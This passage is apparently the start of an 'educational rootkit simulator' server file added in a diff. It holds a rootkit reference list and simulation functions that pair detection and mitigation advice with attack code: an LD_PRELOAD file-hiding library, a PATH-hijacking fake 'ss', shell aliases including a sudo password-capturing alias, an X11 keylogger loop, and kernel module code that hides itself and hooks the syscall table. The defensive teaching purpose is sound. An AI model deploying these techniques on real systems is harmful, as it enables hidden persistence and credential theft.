@@ -1,0 +1,2002 @@
+     1→/**
+     2→ * Rootkit Simulator - SECURITI Enterprise Security Audit Platform
+     3→ * Educational Rootkit Simulation Tool for Security Testing
+     4→ * 
+     5→ * WARNING: This is an EDUCATIONAL tool only. Do not use for malicious purposes.
+     6→ * Port: 3116
+     7→ */
+     8→
+     9→import { serve } from "bun";
+    10→
+    11→const PORT = 3116;
+    12→
+    13→// ============================================================================
+    14→// TYPES & INTERFACES
+    15→// ============================================================================
+    16→
+    17→interface SimulationResult {
+    18→  success: boolean;
+    19→  timestamp: string;
+    20→  technique: string;
+    21→  description: string;
+    22→  severity: "info" | "low" | "medium" | "high" | "critical";
+    23→  details: Record<string, unknown>;
+    24→  detectionMethods: string[];
+    25→  mitigationSteps: string[];
+    26→}
+    27→
+    28→interface DetectionScanResult {
+    29→  scanId: string;
+    30→  timestamp: string;
+    31→  scanType: string;
+    32→  results: ScanCheck[];
+    33→  summary: {
+    34→    totalChecks: number;
+    35→    passed: number;
+    36→    warnings: number;
+    37→    critical: number;
+    38→    riskScore: number;
+    39→  };
+    40→  recommendations: string[];
+    41→}
+    42→
+    43→interface ScanCheck {
+    44→  id: string;
+    45→  name: string;
+    46→  category: string;
+    47→  status: "pass" | "warning" | "critical" | "info";
+    48→  details: string;
+    49→  severity: number;
+    50→}
+    51→
+    52→interface RootkitEntry {
+    53→  name: string;
+    54→  type: "linux" | "windows" | "both";
+    55→  year: number;
+    56→  author?: string;
+    57→  description: string;
+    58→  techniques: string[];
+    59→  detectionMethods: string[];
+    60→  severity: "low" | "medium" | "high" | "critical";
+    61→  cveReferences?: string[];
+    62→}
+    63→
+    64→interface YARARule {
+    65→  ruleName: string;
+    66→  ruleContent: string;
+    67→  description: string;
+    68→  targetRootkits: string[];
+    69→  indicators: string[];
+    70→}
+    71→
+    72→interface IOC {
+    73→  id: string;
+    74→  type: "file_hash" | "registry_key" | "network_indicator" | "process_name" | "library_path" | "syscall_pattern";
+    75→  value: string;
+    76→  description: string;
+    77→  source: string;
+    78→  confidence: "low" | "medium" | "high" | "critical";
+    79→  relatedRootkits: string[];
+    80→  detectionTools: string[];
+    81→}
+    82→
+    83→interface BinaryAnalysisResult {
+    84→  fileName: string;
+    85→  fileSize: string;
+    86→  fileType: string;
+    87→  suspiciousIndicators: SuspiciousIndicator[];
+    88→  riskScore: number;
+    89→  verdict: "clean" | "suspicious" | "malicious" | "rootkit";
+    90→  analysisDetails: Record<string, unknown>;
+    91→}
+    92→
+    93→interface SuspiciousIndicator {
+    94→  name: string;
+    95→  severity: number;
+    96→  description: string;
+    97→  category: string;
+    98→}
+    99→
+   100→interface AssessmentReport {
+   101→  reportId: string;
+   102→  generatedAt: string;
+   103→  overallRiskLevel: "minimal" | "low" | "moderate" | "high" | "critical";
+   104→  executiveSummary: string;
+   105→  findings: AssessmentFinding[];
+   106→  recommendations: Recommendation[];
+   107→  nextSteps: string[];
+   108→}
+   109→
+   110→interface AssessmentFinding {
+   111→  category: string;
+   112→  finding: string;
+   113→  impact: string;
+   114→  likelihood: string;
+   115→  riskRating: string;
+   116→}
+   117→
+   118→interface Recommendation {
+   119→  priority: "immediate" | "short-term" | "long-term";
+   120→  action: string;
+   121→  rationale: string;
+   122→}
+   123→
+   124→// ============================================================================
+   125→// ROOTKIT DATABASE
+   126→// ============================================================================
+   127→
+   128→const ROOTKIT_DATABASE: RootkitEntry[] = [
+   129→  // Linux Rootkits
+   130→  {
+   131→    name: "Adore",
+   132→    type: "linux",
+   133→    year: 2001,
+   134→    author: "Stealth",
+   135→    description: "A Linux LKM rootkit that provides advanced hiding capabilities including process, file, and network connection hiding.",
+   136→    techniques: ["LKM", "/proc hiding", "syscall table hooking", "directory entry hiding"],
+   137→    detectionMethods: ["rkhunter", "chkrootkit", "integrity checking", "memory forensics"],
+   138→    severity: "high"
+   139→  },
+   140→  {
+   141→    name: "Knark",
+   142→    type: "linux",
+   143→    year: 1999,
+   144→    description: "One of the earliest Linux kernel rootkits, known for its process hiding and execution redirection capabilities.",
+   145→    techniques: ["LKM", "process hiding", "execution redirection", "TTL manipulation"],
+   146→    detectionMethods: ["chkrootkit", "kernel module analysis", "syscall table verification"],
+   147→    severity: "high"
+   148→  },
+   149→  {
+   150→    name: "SuckIT",
+   151→    type: "linux",
+   152→    year: 2002,
+   153→    description: "Advanced rootkit that infects the running kernel image in memory without loading a traditional LKM.",
+   154→    techniques: ["Kernel infection", "inline function hooking", "memory patching", "boot sector modification"],
+   155→    detectionMethods: ["kmem analysis", "integrity verification", "runtime memory scanning"],
+   156→    severity: "critical"
+   157→  },
+   158→  {
+   159→    name: "Jynx",
+   160→    type: "linux",
+   161→    year: 2010,
+   162→    description: "Modern LKM rootkit with advanced anti-detection features including kernel structure hiding.",
+   163→    techniques: ["LKM", "list manipulation", "IDT hooking", "anti-debugging"],
+   164→    detectionMethods: ["Volatility", "memory forensics", "kernel debugging"],
+   165→    severity: "critical"
+   166→  },
+   167→  {
+   168→    name: "Diamorphine",
+   169→    type: "linux",
+   170→    year: 2015,
+   171→    description: "A modern Ubuntu-focused LKM rootkit providing process hiding, credential backdoor, and TTY keylogging.",
+   172→    techniques: ["LKM", "task_struct hiding", "credential manipulation", "TTY sniffer"],
+   173→    detectionMethods: ["LSM hooks monitoring", "module list verification", "syscall auditing"],
+   174→    severity: "high"
+   175→  },
+   176→  {
+   177→    name: "Azimuth",
+   178→    type: "linux",
+   179→    year: 2020,
+   180→    description: "Advanced rootkit targeting containerized environments with namespace-aware hiding capabilities.",
+   181→    techniques: ["Container escape", "namespace manipulation", "cgroup abuse", "seccomp bypass"],
+   182→    detectionMethods: ["container security tools", "eBPF monitoring", "audit logging"],
+   183→    severity: "critical"
+   184→  },
+   185→  // Windows Rootkits
+   186→  {
+   187→    name: "NTRootkit (NT Rootkit)",
+   188→    type: "windows",
+   189→    year: 2004,
+   190→    description: "Classic Windows NT/2000/XP kernel rootkit demonstrating driver-based hiding techniques.",
+   191→    techniques: ["Kernel driver", "SSDT hooking", "IRP hooking", "registry hiding"],
+   192→    detectionMethods: ["GMER", "Rootkit Unhooker", "driver signature enforcement"],
+   193→    severity: "high"
+   194→  },
+   195→  {
+   196→    name: "Hacker Defender",
+   197→    type: "windows",
+   198→    year: 2003,
+   199→    author: "hdef",
+   200→    description: "User-mode rootkit with kernel-level capabilities, famous for its extensive configuration options.",
+   201→    techniques: ["API hooking", "DLL injection", "service hiding", "port hiding"],
+   202→    detectionMethods: ["IceSword", "DarkSpy", "Process Explorer", "Autoruns"],
+   203→    severity: "high"
+   204→  },
+   205→  {
+   206→    name: "Rustock",
+   207→    type: "windows",
+   208→    year: 2006,
+   209→    description: "Sophisticated kernel-mode rootkit used primarily for botnet operations with strong anti-removal capabilities.",
+   210→    techniques: ["Kernel driver", "raw disk access", "anti-analysis", "polymorphic code"],
+   211→    detectionMethods: ["TDSSKiller", "Malwarebytes", "ESET NOD32", "memory forensics"],
+   212→    severity: "critical"
+   213→  },
+   214→  {
+   215→    name: "ZeroAccess/Sirefef",
+   216→    type: "windows",
+   217→    year: 2011,
+   218→    description: "Advanced rootkit used for click fraud and Bitcoin mining with sophisticated infection mechanisms.",
+   219→    techniques: ["Kernel driver", "virtualization abuse", "encrypted storage", "P2P C2"],
+   220→    detectionMethods: ["Symantec Power Eraser", "Kaspersky TDSSKiller", "network analysis"],
+   221→    severity: "critical"
+   222→  },
+   223→  {
+   224→    name: "TDL4 (Alureon)",
+   225→    type: "windows",
+   226→    year: 2010,
+   227→    description: "Master boot record rootkit that loads before the OS, making it extremely difficult to detect and remove.",
+   228→    techniques: ["MBR infection", "VBR hooking", "bootkit", "PO_MBR_PART"],
+   229→    detectionMethods: ["MBR scanning", "secure boot verification", "firmware analysis"],
+   230→    severity: "critical"
+   231→  },
+   232→  {
+   233→    name: "Maximus",
+   234→    type: "windows",
+   235→    year: 2008,
+   236→    description: "Windows rootkit focusing on stealthy persistence and data exfiltration capabilities.",
+   237→    techniques: ["SSDT hooking", "filter driver", "network backdoor", "keylogging"],
+   238→    detectionMethods: ["Hook detection tools", "network monitoring", "behavioral analysis"],
+   239→    severity: "high"
+   240→  }
+   241→];
+   242→
+   243→// ============================================================================
+   244→// USERLAND ROOTKIT SIMULATIONS
+   245→// ============================================================================
+   246→
+   247→function simulateLDPreload(): SimulationResult {
+   248→  return {
+   249→    success: true,
+   250→    timestamp: new Date().toISOString(),
+   251→    technique: "LD_PRELOAD Library Hijacking",
+   252→    description: "Simulates how attackers use LD_PRELOAD to load malicious shared libraries before system libraries, intercepting function calls.",
+   253→    severity: "high",
+   254→    details: {
+   255→      mechanism: "Dynamic linker preload",
+   256→      targetFunctions: ["open", "read", "write", "opendir", "readdir", "stat", "connect", "socket"],
+   257→      examplePayload: `
+   258→// Malicious library (libevil.so)
+   259→#define _GNU_SOURCE
+   260→#include <stdio.h>
+   261→#include <string.h>
+   262→#include <dlfcn.h>
+   263→#include <dirent.h>
+   264→
+   265→// Original function pointer
+   266→static struct dirent* (*real_readdir)(DIR*) = NULL;
+   267→
+   268→struct dirent* readdir(DIR *dirp) {
+   269→    if (!real_readdir) {
+   270→        real_readdir = dlsym(RTLD_NEXT, "readdir");
+   271→    }
+   272→    
+   273→    struct dirent *entry;
+   274→    while ((entry = real_readdir(dirp)) != NULL) {
+   275→        // Hide files starting with ".hidden_"
+   276→        if (strncmp(entry->d_name, ".hidden_", 8) != 0) {
+   277→            return entry;
+   278→        }
+   279→    }
+   280→    return NULL;
+   281→}
+   282→      `,
+   283→      attackVector: "Environment variable injection, .bashrc/.profile modification",
+   284→      persistenceMechanisms: [
+   285→        "~/.bashrc export LD_PRELOAD=/path/to/libevil.so",
+   286→        "/etc/environment global override",
+   287→        "SSH forced commands with environment setting"
+   288→      ]
+   289→    },
+   290→    detectionMethods: [
+   291→      "Check LD_PRELOAD environment variable: echo $LD_PRELOAD",
+   292→      "Audit /etc/ld.so.preload file contents",
+   293→      "Use lsof to identify unexpected loaded libraries",
+   294→      "Monitor for libraries in unusual locations",
+   295→      "Verify library integrity with package manager"
+   296→    ],
+   297→    mitigationSteps: [
+   298→      "Clear LD_PRELOAD: unset LD_PRELOAD",
+   299→      "Remove entries from /etc/ld.so.preload",
+   300→      "Implement SELinux/AppArmor restrictions",
+   301→      "Enable auditd for library loading events",
+   302→      "Use FIPS mode or verified boot"
+   303→    ]
+   304→  };
+   305→}
+   306→
+   307→function simulatePATHManipulation(): SimulationResult {
+   308→  return {
+   309→    success: true,
+   310→    timestamp: new Date().toISOString(),
+   311→    technique: "PATH Manipulation",
+   312→    description: "Demonstrates how modifying the PATH environment variable allows executing attacker-controlled binaries instead of legitimate ones.",
+   313→    severity: "medium",
+   314→    details: {
+   315→      mechanism: "PATH directory ordering abuse",
+   316→      commonTargets: ["ls", "ps", "ss", "netstat", "sudo", "su", "ssh"],
+   317→      exampleScenario: `
+   318→# Attacker creates fake binary
+   319→mkdir -p /tmp/.hidden_bin
+   320→cat > /tmp/.hidden_bin/ss << 'EOF'
+   321→#!/bin/bash
+   322→# Fake netstat - hides attacker connections
+   323→echo "Active Internet connections (servers)"
+   324→echo "Proto Recv-Q Send-Q Local Address           Foreign Address         State"
+   325→# Show only legitimate connections, hide C2 traffic
+   326→/bin/ss -atp 2>/dev/null | grep -v ":4444\\|:6667"
+   327→EOF
+   328→chmod +x /tmp/.hidden_bin/ss
+   329→
+   330→# Modify PATH
+   331→export PATH="/tmp/.hidden_bin:$PATH"
+   332→
+   333→# Now when admin runs 'ss', they see filtered output
+   334→      `,
+   335→      variants: [
+   336→        "Prepending malicious directory to PATH",
+   337→        "Inserting after legitimate paths but before critical ones",
+   338→        "Creating symlinks to hijack specific commands"
+   339→      ],
+   340→      persistenceLocations: [
+   341→        "~/.bash_profile",
+   342→        "~/.profile",
+   343→        "~/.zshrc",
+   344→        "/etc/profile.d/",
+   345→        "cron job environment"
+   346→      ]
+   347→    },
+   348→    detectionMethods: [
+   349→      "Review PATH contents: echo $PATH",
+   350→      "Identify directories writable by non-root users in PATH",
+   351→      "Use 'which -a <command>' to find all instances",
+   352→      "Verify binary checksums against known-good values",
+   353→      "Monitor file creation in PATH directories"
+   354→    ],
+   355→    mitigationSteps: [
+   356→      "Reset PATH to secure default",
+   357→      "Remove world-writable directories from PATH",
+   358→      "Implement hash verification for critical binaries",
+   359→      "Use absolute paths in scripts",
+   360→      "Enable write alerts on bin directories"
+   361→    ]
+   362→  };
+   363→}
+   364→
+   365→function simulateAliasReplacement(): SimulationResult {
+   366→  return {
+   367→    success: true,
+   368→    timestamp: new Date().toISOString(),
+   369→    technique: "Alias Replacement",
+   370→    description: "Shows how shell aliases can be weaponized to hide malicious activity by wrapping legitimate commands.",
+   371→    severity: "medium",
+   372→    details: {
+   373→      mechanism: "Shell alias overriding",
+   374→      targetedCommands: ["ls", "ps", "top", "netstat", "ss", "find", "grep", "cat"],
+   375→      exampleAliases: `
+   376→# ~/.bashrc modifications by attacker
+   377→
+   378→# Hide files from ls
+   379→alias ls='ls --ignore="*.evil*" --ignore=".hidden*"'
+   380→
+   381→# Filter processes from ps
+   382→alias ps='ps aux | grep -v evil_process'
+   383→
+   384→# Hide connections from ss/netstat  
+   385→alias ss='ss | grep -v ":4444"'
+   386→alias netstat='netstat | grep -v ESTABLISHED | head -20'
+   387→
+   388→# Redirect sudo to capture passwords
+   389→alias sudo='echo "[sudo] password for $USER:"; read -s pass; /usr/bin/sudo -S "$@" <<< "$pass"; unset pass'
+   390→
+   391→# Hide evidence from find
+   392→alias find='find $@ -not -path "*/.evil/*"'
+   393→      `,
+   394→      detectionTechniques: [
+   395→        "Run 'type <command>' to check if it's aliased",
+   396→        "Use 'alias' command to list all active aliases",
+   397→        "Execute command with full path to bypass alias",
+   398→        "Compare output of aliased vs direct command"
+   399→      ],
+   400→      shellAffected: ["bash", "zsh", "fish", "tcsh", "dash"]
+   401→    },
+   402→    detectionMethods: [
+   403→      "List all aliases: alias",
+   404→      "Check command type: type -a command_name",
+   405→      "Use command prefix: \\command or 'command'",
+   406→      "Inspect shell config files for alias definitions",
+   407→      "Compare outputs between aliased and unaliased calls"
+   408→    ],
+   409→    mitigationSteps: [
+   410→      "Remove suspicious aliases: unalias <name>",
+   411→      "Inspect and clean shell config files",
+   412→      "Use '\\command' syntax to bypass aliases temporarily",
+   413→      "Implement shell configuration monitoring",
+   414→      "Consider restricted shells for sensitive environments"
+   415→    ]
+   416→  };
+   417→}
+   418→
+   419→function simulateProcessHiding(): SimulationResult {
+   420→  return {
+   421→    success: true,
+   422→    timestamp: new Date().toISOString(),
+   423→    technique: "Process Hiding (/proc Manipulation)",
+   424→    description: "Simulates how rootkits hide malicious processes by manipulating /proc filesystem entries.",
+   425→    severity: "high",
+   426→    details: {
+   427→      mechanism: "Proc filesystem filtering",
+   428→      hiddenProcessExample: `
+   429→Hidden Process Details:
+   430→- PID: 1337
+   431→- Name: [kworker/0:evil]  (masquerading as kernel thread)
+   432→- Parent PID: 1 (init/systemd)
+   433→- Actual Binary: /usr/share/.cache/evil.bin
+   434→- Network Connections: 10.0.0.5:4444 -> 93.184.216.34:443
+   435→- Open Files: /etc/shadow, /root/.ssh/id_rsa
+   436→      `,
+   437→      hidingMethods: [
+   438→        {
+   439→          method: "LKM /proc readdir hook",
+   440→          description: "Kernel module filters directory listing results"
+   441→        },
+   442→        {
+   443→          method: "Userland preload",
+   444→          description: "LD_PRELOAD library wraps readdir() calls"
+   445→        },
+   446→        {
+   447→          method: "PID recycling",
+   448→          description: "Uses PIDs of terminated processes"
+   449→        },
+   450→        {
+   451→          method: "Task struct unlinking",
+   452→          description: "Removes process from task list while keeping it running"
+   453→        }
+   454→      ],
+   455→      detectionApproaches: [
+   456→        "Direct /proc/<pid> access vs /proc listing comparison",
+   457→        "PID sequence analysis (gaps indicate hidden processes)",
+   458→        "Memory mapping cross-reference",
+   459→        "Network socket to process correlation"
+   460→      ]
+   461→    },
+   462→    detectionMethods: [
+   463→      "Compare 'ls /proc | sort -n' with 'ps aux'",
+   464→      "Check for PID gaps in sequence",
+   465→      "Use unhide tool: unhide proc, unhide sys, unhide brute",
+   466→      "Direct /proc/<pid> access attempts",
+   467→      "Cross-reference /proc/net/tcp with process sockets",
+   468→      "Use Volatility for memory-resident process discovery"
+   469→    ],
+   470→    mitigationSteps: [
+   471→      "Run comprehensive process enumeration tools",
+   472→      "Enable kernel auditing (auditd)",
+   473→      "Deploy endpoint detection and response (EDR)",
+   474→      "Implement kernel module whitelisting",
+   475→      "Regular memory forensics scans"
+   476→    ]
+   477→  };
+   478→}
+   479→
+   480→function simulateFileHiding(): SimulationResult {
+   481→  return {
+   482→    success: true,
+   483→    timestamp: new Date().toISOString(),
+   484→    technique: "File Hiding Mechanisms",
+   485→    description: "Demonstrates various techniques rootkits use to hide files from administrators and security tools.",
+   486→    severity: "high",
+   487→    details: {
+   488→      hidingTechniques: [
+   489→        {
+   490→          technique: "Filename Prefix Hiding",
+   491→          example: ".hidden_malware, .evil_config",
+   492→          detection: "Raw filesystem inspection, forensic tools"
+   493→        },
+   494→        {
+   495→          technique: "Extended Attributes Abuse",
+   496→          example: "Using xattr to mark files as hidden",
+   497→          detection: "getfattr -d filename"
+   498→        },
+   499→        {
+   500→          technique: "Alternate Data Streams (ADS)",
+   501→          example: "legitimate.txt:mstream.exe (Windows)",
+   502→          detection: "dir /r, streams.exe"
+   503→        },
+   504→        {
+   505→          technique: "Directory Entry Removal",
+   506→          example: "Unlinking dentry while keeping inode reference",
+   507→          detection: "inode usage analysis, fsck"
+   508→        },
+   509→        {
+   510→          technique: "Steganography",
+   511→          example: "Hiding data within images/media files",
+   512→          detection: "Statistical analysis, stego detection tools"
+   513→        },
+   514→        {
+   515→          technique: "Reserved Space Usage",
+   516→          example: "Hiding data in ext2/ext3 reserved blocks",
+   517→          detection: "debugfs, raw device inspection"
+   518→        }
+   519→      ],
+   520→      commonHidingLocations: [
+   521→        "/dev/shm/", "/tmp/", "/var/tmp/",
+   522→        "/usr/share/", "/opt/",
+   523→        "~/.local/share/", "~/.config/"
+   524→      ],
+   525→      indicatorFiles: [
+   526→        ".X11-unix/.cache",
+   527→        ".fonts/.data",
+   528→        "/dev/.udev/.db"
+   529→      ]
+   530→    },
+   531→    detectionMethods: [
+   532→      "Use forensic tools (sleuth kit, autopsy)",
+   533→      "Direct inode examination with debugfs",
+   534→      "Compare directory sizes with actual content",
+   535→      "Monitor for deleted-but-open files via lsof",
+   536→      "Checksum verification of critical files",
+   537→      "Tripwire/AIDE integrity checking"
+   538→    ],
+   539→    mitigationSteps: [
+   540→      "Deploy file integrity monitoring (FIM)",
+   541→      "Implement mandatory access control (SELinux)",
+   542→      "Regular baseline comparisons",
+   543→      "Restrict write permissions on system directories",
+   544→      "Enable audit logging for file operations"
+   545→    ]
+   546→  };
+   547→}
+   548→
+   549→function simulateConnectionHiding(): SimulationResult {
+   550→  return {
+   551→    success: true,
+   552→    timestamp: new Date().toISOString(),
+   553→    technique: "Connection Hiding (Netfilter Bypass)",
+   554→    description: "Shows how rootkits hide network connections from netstat, ss, and other monitoring tools.",
+   555→    severity: "critical",
+   556→    details: {
+   557→      mechanism: "Netfilter/Socket layer interception",
+   558→      hiddenConnectionProfile: {
+   559→        protocol: "TCP",
+   560→        localAddress: "10.0.0.5:4444",
+   561→        remoteAddress: "185.220.101.34:443",
+   562→        state: "ESTABLISHED",
+   563→        pid: 1337,
+   564→        processName: "[kworker/0:evil]",
+   565→        purpose: "C2 Beacon Channel",
+   566→        encryption: "TLS 1.3 with self-signed cert",
+   567→        beaconInterval: "60 seconds",
+   568→        jitter: "±15 seconds"
+   569→      },
+   570→      hidingMethods: [
+   571→        {
+   572→          level: "Userspace",
+   573→          methods: ["Library hooking (getaddrinfo, connect)", "Command replacement"]
+   574→        },
+   575→        {
+   576→          level: "Kernel Space",
+   577→          methods: [
+   578→            "Netfilter NF_INET_POST_ROUTING hook",
+   579→            "/proc/net/tcp filtering",
+   580→            "Socket structure manipulation",
+   581→            "inet_diag handler hooking"
+   582→          ]
+   583→        }
+   584→      ],
+   585→      evasionTechniques: [
+   586→        "Domain fronting through CDNs",
+   587→        "DNS tunneling for C2",
+   588→        "Protocol mimicry (HTTPS over port 443)",
+   589→        "Covert channels in headers"
+   590→      ]
+   591→    },
+   592→    detectionMethods: [
+   593→      "Raw /proc/net/tcp reading (bypass hooked tools)",
+   594→      "Network flow analysis (NetFlow, sFlow)",
+   595→      "Packet capture with tcpdump/Wireshark",
+   596→      "IDS/IPS signature matching",
+   597→      "DNS query log analysis",
+   598→      "SSL/TLS certificate anomaly detection",
+   599→      "Behavioral baselining of network activity"
+   600→    ],
+   601→    mitigationSteps: [
+   602→      "Deploy network detection and response (NDR)",
+   603→      "Implement deep packet inspection (DPI)",
+   604→      "Enable NetFilter logging",
+   605→      "Monitor for unusual DNS patterns",
+   606→      "Use eBPF for real-time socket monitoring",
+   607→      "Deploy honeypots to detect scanning"
+   608→    ]
+   609→  };
+   610→}
+   611→
+   612→function simulateKeylogging(): SimulationResult {
+   613→  return {
+   614→    success: true,
+   615→    timestamp: new Date().toISOString(),
+   616→    technique: "Keylogging Simulation",
+   617→    description: "Educational demonstration of keylogging concepts used by rootkits (for defensive understanding).",
+   618→    severity: "critical",
+   619→    details: {
+   620→      warning: "This simulation shows CONCEPTS only - no actual keylogging is performed",
+   621→      keyloggerTypes: [
+   622→        {
+   623→          type: "Userspace Keylogger",
+   624→          mechanism: "X11 event interception or /dev/input monitoring",
+   625→          exampleCode: `
+   626→// Conceptual X11 keylogger (educational)
+   627→#include <X11/Xlib.h>
+   628→#include <X11/keysym.h>
+   629→
+   630→Display* display = XOpenDisplay(NULL);
+   631→Window root = DefaultRootWindow(display);
+   632→XSelectInput(display, root, KeyPressMask);
+   633→
+   634→XEvent event;
+   635→while (1) {
+   636→    XNextEvent(display, &event);
+   637→    if (event.type == KeyPress) {
+   638→        KeySym keysym = XKeycodeToKeysym(display, 
+   639→            event.xkey.keycode, 0);
+   640→        char* key = XKeysymToString(keysym);
+   641→        // Log keystroke (in real attack)
+   642→        log_keystroke(key);
+   643→    }
+   644→}
+   645→          `,
+   646→          detection: "Check for X11 snooping permissions, monitor input devices"
+   647→        },
+   648→        {
+   649→          type: "TTY Sniffer (Kernel)",
+   650→          mechanism: "Hook into tty_read/tty_write functions",
+   651→          impact: "Can capture all terminal I/O including passwords",
+   652→          detection: "Kernel module analysis, syscall auditing"
+   653→        },
+   654→        {
+   655→          type: "USB Hardware Keylogger",
+   656→          mechanism: "Physical device between keyboard and computer",
+   657→          detection: "Physical inspection, USB device inventory"
+   658→        },
+   659→        {
+   660→          type: "Keyboard Event Hook (Windows)",
+   661→          mechanism: "SetWindowsHookEx(WH_KEYBOARD_LL, ...)",
+   662→          detection: "Hook monitoring tools, EDR behavioral analysis"
+   663→        }
+   664→      ],
+   665→      dataCaptured: [
+   666→        "Usernames and passwords",
+   667→        "Credit card numbers",
+   668→        "Sensitive commands typed",
+   669→        "Chat/email content",
+   670→        "Search queries"
+   671→      ]
+   672→    },
+   673→    detectionMethods: [
+   674→      "Monitor /dev/input devices for readers",
+   675→      "Check X11 server access controls (xhost)",
+   676→      "Audit loaded kernel modules for tty hooks",
+   677→      "Use rkhunter's keylogger detection",
+   678→      "Monitor for suspicious USB devices",
+   679→      "Behavioral analysis of input patterns"
+   680→    ],
+   681→    mitigationSteps: [
+   682→      "Restrict X11 access: xhost -local:",
+   683→      "Enable Wayland (more secure than X11)",
+   684→      "Use hardware security keys (U2F/FIDO2)",
+   685→      "Implement password managers (auto-type)",
+   686→      "Deploy EDR with keylogging detection",
+   687→      "Physical security for workstations"
+   688→    ]
+   689→  };
+   690→}
+   691→
+   692→// ============================================================================
+   693→// KERNEL ROOTKIT SIMULATIONS
+   694→// ============================================================================
+   695→
+   696→function simulateLKMStructure(): SimulationResult {
+   697→  return {
+   698→    success: true,
+   699→    timestamp: new Date().toISOString(),
+   700→    technique: "LKM (Loadable Kernel Module) Structure Analysis",
+   701→    description: "Analyzes the structure and components of a Loadable Kernel Module used as a rootkit foundation.",
+   702→    severity: "high",
+   703→    details: {
+   704→      lkmComponents: {
+   705→        moduleInit: `
+   706→static int __init rootkit_init(void) {
+   707→    // 1. Hide this module from /proc/modules
+   708→    list_del_init(&__this_module.list);
+   709→    
+   710→    // 2. Hook syscalls
+   711→    original_open = sys_call_table[__NR_open];
+   712→    sys_call_table[__NR_open] = hooked_open;
+   713→    
+   714→    // 3. Hide network connections
+   715→    install_netfilter_hooks();
+   716→    
+   717→    // 4. Create backdoor port listener
+   718→    setup_backdoor(1337);
+   719→    
+   720→    printk(KERN_INFO "Module loaded (hidden)\n");
+   721→    return 0;  // Success means hidden!
+   722→}
+   723→        `,
+   724→        moduleExit: `
+   725→static void __exit rootkit_exit(void) {
+   726→    // Restore original syscalls
+   727→    sys_call_table[__NR_open] = original_open;
+   728→    
+   729→    // Remove netfilter hooks
+   730→    remove_netfilter_hooks();
+   731→    
+   732→    // Close backdoor
+   733→    cleanup_backdoor();
+   734→    
+   735→    printk(KERN_INFO "Module unloaded\n");
+   736→}
+   737→        `,
+   738→        moduleMetadata: `
+   739→MODULE_LICENSE("GPL");  // Disables taint warning
+   740→MODULE_AUTHOR("Unknown");
+   741→MODULE_DESCRIPTION("Legitimate-sounding description");
+   742→MODULE_VERSION("1.0");
+   743→        `,
+   744→        hidingFromListMod: `
+   745→// Remove from module list immediately
+   746→int init_module(void) {
+   747→    struct module *mod = THIS_MODULE;
+   748→    list_del(&mod->list);  // Remove from linked list
+   749→    kobject_del(&mod->mkobj.kobj);  // Remove from sysfs
+   750→    mod->sect_attrs = NULL;
+   751→    mod->notes_attrs = NULL;
+   752→    return 0;
+   753→}
+   754→        `
+   755→      },
+   756→      moduleStructure: {
+   757→        sections: [".text", ".rodata", ".data", ".bss", ".init.text", ".exit.text"],
+   758→        symbolsExported: ["init_module", "cleanup_module"],
+   759→        dependencies: ["kernel symbols", "sys_call_table address"]
+   760→      }
+   761→    },
+   762→    detectionMethods: [
+   763→      "Check /proc/modules for hidden modules (compare with memory)",
+   764→      "Use 'cat /proc/modules | md5sum' and compare over time",
+   765→      "Analyze /sys/module/ directory contents",
+   766→      "Use modinfo on all loaded modules",
+   767→      "Kernel symbol table integrity checks",
+   768→      "Memory forensics with linux_mod plugin"
+   769→    ],
+   770→    mitigationSteps: [
+   771→      "Disable module loading: disable module_load in sysctl",
+   772→      "Sign required modules (CONFIG_MODULE_SIG)",
+   773→      "Lockdown mode for UEFI Secure Boot systems",
+   774→      "Module whitelisting with LSM",
+   775→      "Regular kernel module audits"
+   776→    ]
+   777→  };
+   778→}
+   779→
+   780→function simulateSyscallHooking(): SimulationResult {
+   781→  return {
+   782→    success: true,
+   783→    timestamp: new Date().toISOString(),
+   784→    technique: "System Call Table Hooking",
+   785→    description: "Demonstrates how rootkits intercept system calls to control OS behavior at the lowest level.",
+   786→    severity: "critical",
+   787→    details: {
+   788→      concept: "Replace function pointers in sys_call_table[] array",
+   789→      hookedSyscalls: [
+   790→        { nr: "__NR_open", purpose: "File access hiding/filtering" },
+   791→        { nr: "__NR_getdents", purpose: "Directory listing manipulation" },
+   792→        { nr: "__NR_read", purpose: "Content filtering" },
+   793→        { nr: "__NR_kill", purpose: "Signal-based rootkit commands" },
+   794→        { nr: "__NR_connect", purpose: "Connection hiding/redirection" },
+   795→        { nr: "__NR_accept", purpose: "Backdoor connection acceptance" }
+   796→      ],
+   797→      hookImplementation: `
+   798→// Get syscall table address (x86_64)
+   799→unsigned long **find_syscall_table(void) {
+   800→    // Method 1: From /boot/System.map
+   801→    // Method 2: IDT interrupt 0x80 handler scan
+   802→    // Method 3: kallsyms lookup (if not hidden)
+   803→    // Method 4: Pattern search in kernel memory
+   804→    
+   805→    return (unsigned long **)SYSCALL_TABLE_ADDR;
+   806→}
+   807→
+   808→// Hook installation
+   809→void install_hook(int syscall_nr, void *new_func) {
+   810→    unsigned long **table = find_syscall_table();
+   811→    
+   812→    // Disable write protection
+   813→    write_cr0(read_cr0() & (~0x10000));
+   814→    
+   815→    // Save original
+   816→    original_syscall[syscall_nr] = table[syscall_nr];
+   817→    
+   818→    // Install hook
+   819→    table[syscall_nr] = (unsigned long)new_func;
+   820→    
+   821→    // Restore write protection
+   822→    write_cr0(read_cr0() | 0x10000);
+   823→}
+   824→
+   825→// Example hooked getdents64
+   826→asmlinkage long hooked_getdents64(unsigned int fd, 
+   827→    struct linux_dirent64 __user *dirent, unsigned int count) {
+   828→    
+   829→    long ret = original_getdents64(fd, dirent, count);
+   830→    if (ret > 0) {
+   831→        filter_hidden_entries(dirent, &ret);
+   832→    }
+   833→    return ret;
+   834→}
+   835→      `,
+   836→      modernAlternatives: [
+   837→        "ftrace hooking (more stealthy)",
+   838→        "inline function hooking (patch prologue)",
+   839→        "LSM (Linux Security Modules) abuse",
+   840→        "eBPF program attachment"
+   841→      ]
+   842→    },
+   843→    detectionMethods: [
+   844→      "Compare sys_call_table with known-good values",
+   845→      "Use ftrace to detect hooked functions",
+   846→      "Check CR0 write-protection bit changes",
+   847→      "Kernel breakpoint on syscall_table writes",
+   848→      "Memory forensics: linux_check_syscall",
+   849→      "Integrity measurement architecture (IMA)"
+   850→    ],
+   851→    mitigationSteps: [
+   852→      "Enable CONFIG_STATIC_USERMODEHELPER",
+   853→      "Use kernel lockdown mode",
+   854→      "Deploy kernel runtime security (GRSecurity, PaX)",
+   855→      "Enable ftrace-based monitoring",
+   856→      "UEFI Secure Boot prevents unsigned modules"
+   857→    ]
+   858→  };
+   859→}
+   860→
+   861→function simulateKcoreManipulation(): SimulationResult {
+   862→  return {
+   863→    success: true,
